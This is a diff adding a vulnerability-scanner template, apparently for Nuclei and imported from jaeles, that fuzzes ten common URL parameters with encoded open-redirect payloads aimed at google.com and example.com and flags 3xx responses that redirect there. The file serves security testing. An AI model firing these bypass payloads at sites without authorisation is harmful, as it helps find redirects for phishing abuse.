@@ -1,0 +1,100 @@
+id: jaeles-open-param-fuzz-base
+name: Open Redirect FUZZ on Existing Param
+severity: medium
+tags:
+- open-redirect
+- redirect
+- jaeles
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /?id={{payload}}
+  - /?q={{payload}}
+  - /?url={{payload}}
+  - /?page={{payload}}
+  - /?file={{payload}}
+  - /?path={{payload}}
+  - /?search={{payload}}
+  - /?redirect={{payload}}
+  - /?next={{payload}}
+  - /?lang={{payload}}
+  attack: batteringram
+  payloads:
+    payload:
+    - google.com
+    - /google.com
+    - \google.com
+    - //google.com/
+    - \/\/google.com/
+    - '%00\/\/google.com/'
+    - /%00/google.com/
+    - /%09/google.com/
+    - /%0a/google.com/
+    - /%0d/google.com/
+    - ////google.com/%2f%2e%2e
+    - /%5cgoogle.com/%2f%2e%2e
+    - /〱google.com/%2f%2e%2e
+    - '@google.com'
+    - '{{prefix}}google.com'
+    - /{{prefix}}google.com
+    - \{{prefix}}google.com
+    - //{{prefix}}google.com/
+    - \/\/{{prefix}}google.com/
+    - '%00\/\/{{prefix}}google.com/'
+    - ////{{prefix}}google.com/%2f%2e%2e
+    - /%5c{{prefix}}google.com/%2f%2e%2e
+    - /〱{{prefix}}google.com/%2f%2e%2e
+    - '@{{prefix}}google.com'
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - ((status_code >= 300) && (status_code < 400) && regex("Location:\\s(http|https?:)([\\/]+)google.com", header))
+- method: GET
+  path:
+  - /?id={{payload}}
+  - /?q={{payload}}
+  - /?url={{payload}}
+  - /?page={{payload}}
+  - /?file={{payload}}
+  - /?path={{payload}}
+  - /?search={{payload}}
+  - /?redirect={{payload}}
+  - /?next={{payload}}
+  - /?lang={{payload}}
+  attack: batteringram
+  payloads:
+    payload:
+    - example.com
+    - /example.com
+    - \example.com
+    - //example.com/
+    - \/\/example.com/
+    - '%00\/\/example.com/'
+    - /%00/example.com/
+    - /%09/example.com/
+    - /%0a/example.com/
+    - /%0d/example.com/
+    - ////example.com/%2f%2e%2e
+    - /%5cexample.com/%2f%2e%2e
+    - /〱example.com/%2f%2e%2e
+    - '@example.com'
+    - '{{prefix}}example.com'
+    - /{{prefix}}example.com
+    - \{{prefix}}example.com
+    - //{{prefix}}example.com/
+    - \/\/{{prefix}}example.com/
+    - '%00\/\/{{prefix}}example.com/'
+    - ////{{prefix}}example.com/%2f%2e%2e
+    - /%5c{{prefix}}example.com/%2f%2e%2e
+    - /〱{{prefix}}example.com/%2f%2e%2e
+    - '@{{prefix}}example.com'
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - ((status_code >= 300) && (status_code < 400) && regex("Location:\\s(http|https?:)([\\/]+)example.com", header))
